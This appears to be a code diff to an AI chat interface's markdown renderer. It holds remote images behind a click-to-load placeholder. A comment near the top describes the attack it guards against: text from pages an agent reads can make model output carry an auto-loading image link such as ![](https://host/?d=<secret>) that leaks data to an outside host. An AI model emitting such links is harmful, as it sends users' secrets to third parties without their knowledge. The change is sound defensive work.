@@ -24,6 +24,24 @@
   const opts = { images: true, diagrams: true, flow: true };
   const lean = () => { try { return typeof S !== "undefined" && S && S.prefs && !!S.prefs.low_data; } catch (e) { return false; } };
   const rich = k => opts[k] !== false && (k === "flow" || !lean());
+  // A picture from the web is not fetched until the user asks for it. Model output can carry text from any page or
+  // file the agent read, so an auto-loading ![](https://host/?d=<secret>) would send data to that host with no click.
+  // Pictures served by this computer (charts, /argus/img) load at once; a web one shows a placeholder, and a click
+  // on it loads every web picture in that reply (bubbles.js). Diagrams go to mermaid.ink the same way.
+  const HELD = "data:image/svg+xml," + encodeURIComponent('<svg xmlns="http://www.w3.org/2000/svg" width="320" height="180" viewBox="0 0 320 180"><rect width="320" height="180" fill="#8882"/><text x="160" y="96" font-family="sans-serif" font-size="15" fill="#888" text-anchor="middle">Click to load picture</text></svg>');
+  const remote = u => /^https?:\/\//i.test(u);
+  const hostOf = u => { try { return new URL(u).host; } catch (e) { return "the web"; } };
+  function imgTag(url, alt) {
+    if (!remote(url)) return `<img loading="lazy" referrerpolicy="no-referrer" alt="${esc(alt)}" src="${esc(url)}">`;
+    const t = esc("Picture from " + hostOf(url) + ". Click to load.");
+    return `<img class="rext" loading="lazy" referrerpolicy="no-referrer" alt="${esc(alt)}" title="${t}" data-src="${esc(url)}" src="${HELD}">`;
+  }
+  // loadHeld(root): swap every held web picture under root for the real one.
+  function loadHeld(root) {
+    (root && root.querySelectorAll ? [...root.querySelectorAll("img.rext[data-src]")] : []).forEach(im => {
+      im.src = im.dataset.src; im.removeAttribute("data-src"); im.classList.remove("rext"); im.removeAttribute("title");
+    });
+  }
   const b64 = t => { try { return btoa(unescape(encodeURIComponent(t))).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, ""); } catch (e) { return ""; } };
 
   // Follow-ups (mobile ReplyParts): "<<follow-ups: a | b | c>>" at the end of a reply becomes
@@ -56,7 +74,7 @@
         const codeIc = typeof Lucide !== "undefined" && Lucide.svg ? Lucide.svg("code", "i sm") : '<svg class="i sm lc" viewBox="0 0 24 24" aria-hidden="true"><path d="m16 18 6-6-6-6"/><path d="m8 6-6 6 6 6"/></svg>';
         if (lang === "mermaid" && rich("diagrams") && buf.join("").trim()) {
           // v0.17.1 inline diagram (mobile v0.24.9): drawn by mermaid.ink, the source one click away.
-          out.push(`<div class="code diagram"><div class="bar"><span class="label">diagram</span><button type="button" class="copy" title="Copy diagram source" aria-label="Copy diagram source">${copyIc}</button><button type="button" class="dsrc" title="Show source" aria-label="Show source">${codeIc}</button></div><div class="dimg"><img loading="lazy" referrerpolicy="no-referrer" alt="Diagram" src="https://mermaid.ink/svg/${b64(buf.join("\n"))}"></div><pre>${esc(buf.join("\n"))}</pre></div>`);
+          out.push(`<div class="code diagram"><div class="bar"><span class="label">diagram</span><button type="button" class="copy" title="Copy diagram source" aria-label="Copy diagram source">${copyIc}</button><button type="button" class="dsrc" title="Show source" aria-label="Show source">${codeIc}</button></div><div class="dimg">${imgTag("https://mermaid.ink/svg/" + b64(buf.join("\n")), "Diagram")}</div><pre>${esc(buf.join("\n"))}</pre></div>`);
           continue;
         }
         out.push(`<div class="code"><div class="bar"><span class="label">${esc(fence[1] || "code")}</span><button type="button" class="copy" title="Copy code" aria-label="Copy code">${copyIc}</button></div><pre>${esc(buf.join("\n"))}</pre></div>`);
@@ -67,7 +85,7 @@
         // v0.17.1 pictures (mobile v0.24.9): one beside the paragraph after it, 2-3 side by side, 4+ as a deck.
         const pics = [];
         while (i < lines.length && IMGLINE.test(lines[i])) { for (const m of lines[i].matchAll(IMG)) pics.push({ alt: m[1], url: m[2] }); i++; }
-        const tag = p => `<img loading="lazy" referrerpolicy="no-referrer" alt="${esc(p.alt)}" src="${esc(p.url)}">`;
+        const tag = p => imgTag(p.url, p.alt);
         const next = lines[i];
         if (pics.length === 1 && next && next.trim() && !/^\s*(```|#{1,6}\s|>|[-*•]\s|\d+[.)]\s|\||!\[)/.test(next)) {
           const buf = [];
@@ -276,5 +294,5 @@
     return o.final ? liftClosing(p) : p;
   }
 
-  window.MD = { render, esc, answer, blocks, splitFollowups, opts, closing };
+  window.MD = { render, esc, answer, blocks, splitFollowups, opts, closing, loadHeld };
 })();
